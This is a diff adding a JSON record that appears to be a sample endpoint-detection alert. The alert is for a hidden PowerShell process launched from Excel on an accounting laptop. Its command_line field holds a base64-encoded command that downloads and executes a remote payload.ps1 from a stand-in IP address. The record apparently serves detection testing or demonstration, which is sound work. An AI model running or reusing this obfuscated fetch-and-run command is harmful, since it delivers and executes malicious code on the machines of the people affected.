@@ -1,0 +1,21 @@
+{
+  "detection_id": "CS-DET-2026-1001",
+  "detection_name": "Suspicious PowerShell Download",
+  "alert_source": "CrowdStrike Falcon",
+  "event_timestamp": "2026-08-06T18:42:16Z",
+  "severity_name": "High",
+  "user_name": "asmith",
+  "department": "Accounting",
+  "device_name": "ACC-LT-118",
+  "platform_name": "Windows 11",
+  "local_ip": "10.20.18.44",
+  "device_risk": "High",
+  "file_name": "powershell.exe",
+  "parent_details": {
+    "file_name": "EXCEL.EXE"
+  },
+  "command_line": "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAwAC4AMgAuADIAMAA6ADgAMAA4ADAALwBwAGEAeQBsAG8AYQBkAC4AcABzADEAJwApAA==",
+  "remote_ip": "192.0.2.20",
+  "remote_port": 8080,
+  "url": "http://192.0.2.20:8080/payload.ps1"
+}
